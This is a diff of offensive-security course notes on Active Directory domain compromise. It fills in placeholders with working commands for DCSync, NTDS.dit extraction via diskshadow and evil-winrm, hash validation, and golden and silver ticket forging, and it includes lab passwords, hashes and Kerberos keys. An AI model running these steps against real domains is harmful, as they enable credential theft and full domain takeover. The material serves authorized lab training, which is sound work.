@@ -2,14 +2,19 @@
 id: M09-STUDENT-NOTES
 title: M09 Student Notes
 type: student-notes
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [student]
 export: include
-last_reviewed: 2026-08-06
+last_reviewed: 2026-09-22
 tags: [active-directory, domain-compromise, kerberos, credential-material]
 module: M09
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-09-22
 ---
 
 # M09 — AD Domain Compromise
@@ -19,7 +24,7 @@ module: M09
 M09 shows what changes when compromise moves from one account or one workstation to the identity control plane of the domain. You will compare DCSync, `NTDS.dit` exposure, and backup-mediated access through the M08 `ehrmantraut` handoff. You will then connect domain credential material to golden and silver ticket concepts, perform controlled validation, and prepare a clean handoff to M10.
 
 > [!danger] Authorized LAB-03 only
-> Run M09 workflows only inside your assigned isolated LAB-03 environment, against the hosts, accounts, services, and placeholders authorized by the instructor. Stop immediately if a target, address, account, file, or output appears outside the assigned course lab.
+> Run M09 workflows only inside your assigned isolated LAB-03 environment, against the hosts, accounts, services, and workflows authorized by the instructor. Stop immediately if a target, address, account, file, or output appears outside the assigned course lab.
 
 ## Starting Point
 
@@ -107,7 +112,7 @@ The key concept is the `DS-Replication-Get-Changes-All` extended right. Domain c
 Running the approved tool path writes output files with the instructor-defined prefix. The `-just-dc` concept tells the tool to obtain domain credential material from the domain controller path.
 
 ```text
-<PLACEHOLDER - impacket secretsdump with justdc and save to files>
+impacket-secretsdump -outputfile ~/M09/lospollos_hashes -just-dc LOSPOLLOS/superlab_svc:"MYpassword123#"@10.10.10.10
 ```
 
 You may hear about related options such as `-just-dc-ntlm`, `-just-dc-user <USERNAME>`, `-pwd-last-set`, `-history`, and `-user-status`. In M09, use only the options authorized by the instructor. The learning objective is not to collect the largest dump. It is to prove and interpret the domain-level result safely.
@@ -115,7 +120,9 @@ You may hear about related options such as `-just-dc-ntlm`, `-just-dc-user <USER
 #### Listing hashes, Kerberos keys, and cleartext categories
 
 ```text
-<PLACEHOLDER - list files created from previous command>
+ls
+
+lospollos_hashes.ntds  lospollos_hashes.ntds.cleartext  lospollos_hashes.ntds.kerberos
 ```
 
 Record:
@@ -133,8 +140,12 @@ Do not paste broad raw output into your notes.
 
 Mimikatz DCSync is instructor demonstration/reference only in M09.
 
-```text
-<PLACEHOLDER - code to use mimikatz for this>
+```powershell
+PS C:\> .\mimikatz.exe
+
+mimikatz # privilege::debug
+
+mimikatz # lsadump::dcsync /domain:lospollos.local /user:lospollos\administrator
 ```
 
 You should be able to explain that the Impacket and Mimikatz examples exercise the same broad concept: using replication-capable rights to obtain domain credential material.
@@ -218,7 +229,13 @@ Backup Operators is not identical to Domain Admin. The distinction matters. Doma
 Checking privileges showed `SeBackupPrivilege` and `SeRestorePrivilege`. These rights allow protected system files to be read if used correctly.
 
 ```text
-<PLACEHOLDER - CODE TO CHECK BACKUP OPERATORS OUTBOUND CONTROL>
+nxc ldap 10.10.10.10 -d lospollos.local -u w.white -p 'Password1' \
+  --query "(sAMAccountName=ehrmantraut)" \
+  "cn,sAMAccountName,distinguishedName"
+
+nxc ldap 10.10.10.10 -d lospollos.local -u w.white -p 'Password1' \
+  --query "(&(objectClass=group)(member=CN=ehrmantraut,CN=Users,DC=lospollos,DC=local))" \
+  "cn,distinguishedName"
 ```
 
 There are multiple methods to conduct this kind of exposure in controlled environments, including:
@@ -234,14 +251,28 @@ High-level flow:
 1. Use diskshadow to create and expose a shadow copy.
 2. Robocopy `C:\Windows\NTDS\NTDS.dit` and the SYSTEM registry hive from the snapshot to an instructor-approved location.
 3. Transfer those files to the attack host using only the instructor-approved method.
-4. Process the material locally through the approved placeholder-governed workflow.
+4. Process the material locally through the approved workflow.
 
 ### Extracting `NTDS.dit` — diskshadow and robocopy
 
 Prepare the script and upload it to the authorized Windows host as directed.
 
-```text
-<PLACEHOLDER - SCRIPT FOR DISKSHADOW>
+```bash
+nano exploit.dsh
+
+unix2dos exploit.dsh
+```
+Script content:
+```powershell
+set verbose on
+set metadata c:\\programdata\\meta.cab
+set context clientaccessible
+set context persistent
+begin backup
+add volume c: alias cddrive
+create
+expose %cddrive% z:
+end backup
 ```
 
 The script concept normally includes verbose output, metadata file location, a client-accessible persistent context, a backup block, a C: drive alias, a shadow-copy creation action, an exposed drive letter such as `Z:`, and an end-backup step.
@@ -249,7 +280,13 @@ The script concept normally includes verbose output, metadata file location, a c
 Create the shadow copy with diskshadow:
 
 ```text
-<PLACEHOLDER - CODE FOR ROBOCOPY>
+evil-winrm -i 10.10.10.10 -u ehrmantraut -p 'Password1@'
+
+*Evil-WinRM* PS C:\Users\ehrmantraut\Documents>cd c:\programdata
+
+*Evil-WinRM* PS C:\programdata> upload exploit.dsh
+
+*Evil-WinRM* PS C:\programdata> diskshadow /s c:\\programdata\\exploit.dsh
 ```
 
 `NTDS.dit` contains the domain database, but the stored secrets are not useful by themselves. The SYSTEM hive contains supporting material needed to process protected credential data from `NTDS.dit`; without matching supporting material, the database may be copied but the credential material cannot be reliably extracted.
@@ -257,27 +294,34 @@ Create the shadow copy with diskshadow:
 Extract `NTDS.dit` and the SYSTEM hive to the approved staging location:
 
 ```text
-<PLACEHOLDER - CODE FOR ROBOCOPY CONTINUED>
+robocopy /b Z:\Windows\ntds . ntds.dit
+
+Evil-WinRM* PS C:\programdata> reg save HKLM\SYSTEM C:\\programdata\\SYSTEM
+
+Evil-WinRM* PS C:\programdata> dir
+ntds.dit
+SYSTEM
 ```
 
 Transfer the approved files to your attack host:
 
 ```text
-<PLACEHOLDER - DOWNLOAD FILES>
+Evil-WinRM* PS C:\programdata> download ntds.dit
+Evil-WinRM* PS C:\programdata> download system
 ```
 
 ## 5. Domain hash exposure and takeover implications
 
 With `NTDS.dit` and SYSTEM on the attack host, use the approved local extraction workflow:
 
-```text
-<PLACEHOLDER - impacket-secretsdump LOCAL>
+```
+impacket-secretsdump -ntds ntds.dit -system system LOCAL
 ```
 
 After extracting approved output, validate only what the instructor authorizes:
 
 ```text
-<PLACEHOLDER - VALIDATE OBTAINED CREDS>
+nxc smb 10.10.10.10 -d lospollos.local -u g.fring -H b131e5513600c31d670d59b99b4dbce0
 ```
 
 The expected conclusion is not simply “the command worked.” The expected conclusion is that backup-related access can become a domain-compromise path when it exposes domain-controller credential material.
@@ -342,14 +386,14 @@ First, collect the required domain parameters.
 
 ##### 1. Enumerate the domain SID
 
-```text
-<PLACEHOLDER - impacket lookupsid find domain sid>
+```bash
+impacket-lookupsid lospollos.local/w.white:Password1@hermanos-dc.lospollos.local -domain-sids
 ```
 
 Example output:
 
 ```text
-<PLACEHOLDER - EXAMPLE OUTPUT>
+Domain SID is: S-1-5-21-2146669661-3929778639-2536249391
 ```
 
 This provides the domain SID and user/RID context useful for choosing the impersonation identity.
@@ -359,7 +403,7 @@ This provides the domain SID and user/RID context useful for choosing the impers
 From your DCSync or NTDS output, identify the approved AES256 key category for `krbtgt`.
 
 ```text
-<PLACEHOLDER - AES FOR KRBTGT>
+krbtgt:aes256-cts-hmac-sha1-96:9ad9c539ee5868efdf5753b90ecbb15cd5c402b517a1db6bbe3f53ed9a96ebee
 ```
 
 > [!note]
@@ -367,45 +411,54 @@ From your DCSync or NTDS output, identify the approved AES256 key category for `
 
 ##### 3. Forge the golden ticket
 
-```text
-<PLACEHOLDER - impacket-ticketer code>
+```bash
+impacket-ticketer \
+  -aesKey 9ad9c539ee5868efdf5753b90ecbb15cd5c402b517a1db6bbe3f53ed9a96ebee \
+  -domain-sid S-1-5-21-2146669661-3929778639-2536249391 \
+  -domain lospollos.local \
+  -user-id 500 \
+  -groups 512 \
+  Administrator
 ```
 
 Breakdown:
+- `impacket-ticketer` — Tool used to forge Kerberos tickets
+- `-aesKey <key>` — krbtgt AES256 key (preferred over NT hash)
+- `-domain-sid <SID>` — Domain SID
+- `-domain lospollos.local` — Target domain
+- `-user-id 500` — RID for Administrator
+- `-groups 512` — Domain Admins group
+- `Administrator` — User to impersonate
 
-```text
-<PLACEHOLDER - BREAKDOWN OF COMMAND ABOVE>
-```
 
 This generates a Kerberos ticket file:
 
 ```text
-<PLACEHOLDER - CCACHE FILE NAME>
+Administrator.ccache
 ```
 
 ##### 4. Load the ticket
 
 ```text
-<PLACEHOLDER - EXPORT CCACHE FILE>
+export KRB5CCNAME=Administrator.ccache
 ```
 
 Optional validation:
 
 ```text
-<PLACEHOLDER - KLIST>
+klist
 ```
 
 ##### 5. Execute the approved Kerberos validation
 
 ```text
-<PLACEHOLDER - impacket-psexec with ticket>
+impacket-psexec -k -no-pass -dc-ip 10.10.10.10 hermanos-dc.lospollos.local
 ```
 
 Key flags:
-
-```text
-<PLACEHOLDER - BREAKDOWN OF COMMAND ABOVE>
-```
+- `-k` — Use Kerberos authentication
+- `-no-pass` — Do not prompt for password (uses ticket)
+- `-dc-ip` — Explicit domain controller (improves reliability)
 
 Operational notes:
 
@@ -430,7 +483,7 @@ Golden tickets may be difficult to distinguish from legitimate Kerberos tickets 
 
 A silver ticket is narrower than a golden ticket. A golden ticket forges a TGT using KRBTGT material. A silver ticket forges a service ticket for a specific service using the key material of the account that owns the target SPN.
 
-In M09, the service context is CIFS/SMB on `hermanos-dc`, but the exact SPN remains controlled by the instructor placeholder.
+In M09, the service context is CIFS/SMB on `hermanos-dc`, but the exact SPN remains controlled by the instructor.
 
 Required input categories:
 
@@ -443,26 +496,26 @@ Required input categories:
 
 ### Performing the attack from Linux
 
-From the golden ticket stage, you already have the domain SID. The instructor will identify the approved service context and placeholder values.
+From the golden ticket stage, you already have the domain SID. The instructor will identify the approved service context and according values.
 
 #### 1. Required inputs
 
 Domain SID:
 
 ```text
-<PLACEHOLDER - EXAMPLE SID>
+S-1-5-21-2146669661-3929778639-2536249391
 ```
 
 Machine account AES256 key:
 
 ```text
-<PLACEHOLDER - MACHINE ACCOUNT AES>
+HERMANOS-DC$:aes256-cts-hmac-sha1-96:214fb078e5e70a15999d3bb0292a6793f204b3b710ec7e027bc0cc060b99451a
 ```
 
 Target SPN:
 
 ```text
-<PLACEHOLDER - EXAMPLE SPN>
+cifs/hermanos-dc.lospollos.local
 ```
 
 `cifs` stands for Common Internet File System, the SMB file-sharing and remote-administration service context. Tools that use SMB require the correct CIFS service ticket for the target service.
@@ -473,31 +526,51 @@ Target SPN:
 #### 2. Forge the silver ticket
 
 ```text
-<PLACEHOLDER - CODE FOR impacket-ticketer>
+impacket-ticketer \
+  -aesKey 214fb078e5e70a15999d3bb0292a6793f204b3b710ec7e027bc0cc060b99451a \
+  -domain-sid S-1-5-21-2146669661-3929778639-2536249391 \
+  -domain lospollos.local \
+  -spn cifs/hermanos-dc.lospollos.local \
+  -user-id 500 \
+  -groups 512 \
+  Administrator
 ```
 
 Breakdown:
-
-```text
-<PLACEHOLDER - BREAKDOWN OF COMMAND ABOVE>
-```
+- `impacket-ticketer`  
+    Tool used to forge Kerberos tickets (including Silver Tickets).
+- `-aesKey <key>`  
+    AES256 key of the **machine account (`HERMANOS-DC$`)**, used to sign the ticket.
+- `-domain-sid <Domain SID>`  
+    Ensures correct domain identity mapping.
+- `-domain lospollos.local`  
+    Kerberos realm.
+- `-spn cifs/hermanos-dc.lospollos.local`  
+    Target service (SMB).  
+    Ticket is valid **only for this SPN**.
+- `-user-id 500`  
+    RID of Administrator.
+- `-groups 512`  
+    Embeds Domain Admin privileges.
+- `Administrator`  
+    User being impersonated.
 
 #### 3. Load the ticket
 
 ```text
-<PLACEHOLDER - EXPORT CCACHE FILE>
+export KRB5CCNAME=Administrator.ccache
 ```
 
 Optional validation:
 
 ```text
-<PLACEHOLDER - klist command>
+klist
 ```
 
 #### 4. Execute via SMB where authorized
 
 ```text
-<PLACEHOLDER - impacket-psexec with ticket>
+impacket-psexec -k -no-pass -dc-ip 10.10.10.10 hermanos-dc.lospollos.local
 ```
 
 ### Key notes
@@ -506,7 +579,7 @@ Optional validation:
 - The ticket is valid only for:
 
     ```text
-    <PLACEHOLDER - SPN>
+    cifs/hermanos-dc.lospollos.local
     ```
 
 - The KDC is not contacted for the forged service ticket workflow itself.
@@ -553,7 +626,7 @@ I am validating that <TECHNIQUE> provides <EXPECTED ACCESS OR IDENTITY CONTEXT> 
 
 ### Approved proof actions
 
-Use only the proof action named by the instructor. For normal M09 delivery, this is bounded SMB/CIFS validation against `hermanos-dc`. Remote command validation is allowed only if the instructor explicitly authorizes the placeholder workflow.
+Use only the proof action named by the instructor. For normal M09 delivery, this is bounded SMB/CIFS validation against `hermanos-dc`. Remote command validation is allowed only if the instructor explicitly authorizes the workflow.
 
 ### Evidence standard
 
@@ -564,7 +637,7 @@ Record:
 - identity context;
 - target host and service;
 - technique;
-- command/output placeholder reference;
+- command/output reference;
 - result;
 - interpretation; and
 - stop boundary.
